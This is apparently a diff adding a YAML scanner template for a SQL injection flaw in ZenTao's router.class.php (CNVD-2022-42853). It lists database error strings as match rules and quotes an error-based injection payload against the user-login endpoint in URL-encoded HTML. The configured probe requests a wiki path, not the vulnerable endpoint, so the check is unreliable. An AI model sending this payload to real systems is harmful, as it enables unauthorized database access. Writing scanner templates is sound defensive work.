@@ -1,0 +1,82 @@
+Id:
+VulnIde: 'vuln-Tss-4547'
+Name: '禅道 router.class.php SQL注入漏洞(cnvd-2022-42853)'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/wiki/cms/禅道/禅道'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】禅道 router.class.php SQL注入漏洞(cnvd-2022-42853)
+  
+  【复现要点（语料节选）】
+  %3C!doctype lake%3E %3Cpre class="brush:bash;toolbar:false"%3EPOST /zentao/user-login.html
+  account=admin%27+and+%28select+extractvalue%281%2Cconcat%280x7e%2C%28select+user%28%29%29%2C0x7e%29%29%29%23%3C/pre%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3E%3Ca href="d52aa27fe34d05c760e8e4d67b24f0c1" target="_blank"%3Ehttp://wiki.peiqi.tech/wiki/cms/禅道/禅道 16.5 router.class.php SQL注入漏洞.html%3C/a%3E%3C/p%3E
+  
+  【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+  【语料来源】xsssql（xsssql/aid-4628）
+Solution: |-
+  使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=104628
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 禅道 router.class.php SQL注入漏洞(cnvd-2022-42853)
+    Description: |
+      【语料描述】禅道 router.class.php SQL注入漏洞(cnvd-2022-42853)
+      
+      【复现要点（语料节选）】
+      %3C!doctype lake%3E %3Cpre class="brush:bash;toolbar:false"%3EPOST /zentao/user-login.html
+      account=admin%27+and+%28select+extractvalue%281%2Cconcat%280x7e%2C%28select+user%28%29%29%2C0x7e%29%29%29%23%3C/pre%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3E%3Ca href="d52aa27fe34d05c760e8e4d67b24f0c1" target="_blank"%3Ehttp://wiki.peiqi.tech/wiki/cms/禅道/禅道 16.5 router.class.php SQL注入漏洞.html%3C/a%3E%3C/p%3E
+      
+      【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+      【语料来源】xsssql（xsssql/aid-4628）
+    Solution: |
+      使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: SQL Injection (xsssql aid-4628)
+    Description: |
+      [Corpus] SQL Injection in the component described by the article (aid-4628). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Use parameterized queries / prepared statements and strictly validate user input; apply least-privilege DB accounts; disable verbose error output.
+    AffectedProducts: ""
